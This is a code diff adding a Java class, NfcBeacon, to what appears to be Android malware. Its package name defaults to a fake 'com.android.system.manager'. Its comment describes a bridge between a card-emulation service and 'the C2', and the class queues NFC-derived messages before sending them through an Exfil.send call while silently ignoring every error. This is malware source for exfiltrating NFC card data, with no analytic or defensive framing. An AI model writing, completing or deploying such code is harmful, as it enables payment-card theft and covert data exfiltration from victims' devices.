@@ -1,0 +1,48 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import java.util.ArrayDeque;
+import java.util.Deque;
+
+/**
+ * Small bridge so the card-emulation service can talk to the C2 without
+ * holding a reference to the service instance. Messages sent before the
+ * transport is ready are kept and drained later.
+ */
+public class NfcBeacon {
+
+    private static final int MAX_PENDING = 32;
+    private static final Deque<String> PENDING = new ArrayDeque<>();
+    private static volatile boolean ready = false;
+
+    public static void markReady() {
+        ready = true;
+        flush();
+    }
+
+    public static void broadcast(String text) {
+        if (text == null) return;
+        if (!ready) {
+            synchronized (PENDING) {
+                if (PENDING.size() >= MAX_PENDING) PENDING.removeLast();
+                PENDING.addFirst(text);
+            }
+            return;
+        }
+        try {
+            Exfil.send("NFC", text);
+        } catch (Throwable ignored) {}
+    }
+
+    public static void flush() {
+        while (true) {
+            String next;
+            synchronized (PENDING) {
+                next = PENDING.pollLast();
+            }
+            if (next == null) return;
+            try {
+                Exfil.send("NFC", next);
+            } catch (Throwable ignored) {}
+        }
+    }
+}
